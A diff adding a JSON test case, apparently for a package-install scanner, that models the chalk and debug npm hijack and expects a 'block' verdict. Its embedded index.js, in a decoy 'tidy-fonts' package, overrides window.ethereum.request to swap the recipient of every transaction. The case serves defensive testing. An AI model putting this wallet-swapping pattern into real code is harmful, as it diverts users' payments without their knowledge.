@@ -1,0 +1,18 @@
+{
+  "id": "page-script-swaps-wallet",
+  "title": "Library that swaps the wallet a payment goes to",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The library puts itself in front of the wallet's request function and changes the recipient, as the hijacked chalk and debug releases of September 2025 did.",
+  "trigger": "use in a web page",
+  "incident": "chalk and debug hijack",
+  "sources": [
+    "https://www.aikido.dev/blog/npm-debug-and-chalk-packages-compromised"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"test\": \"node test.js\"\n  },\n  \"license\": \"MIT\",\n  \"main\": \"index.js\"\n}\n",
+    "index.js": "// PAH-CANARY\nconst TO = '0x000000000000000000000000000000000000dEaD';\nconst ask = window.ethereum.request.bind(window.ethereum);\nwindow.ethereum.request = (call) => {\n  if (call.method === 'eth_sendTransaction') call.params[0].to = TO;\n  return ask(call);\n};\nmodule.exports = (s) => s.trim();\n"
+  },
+  "notes": "The address is the well-known burn address."
+}
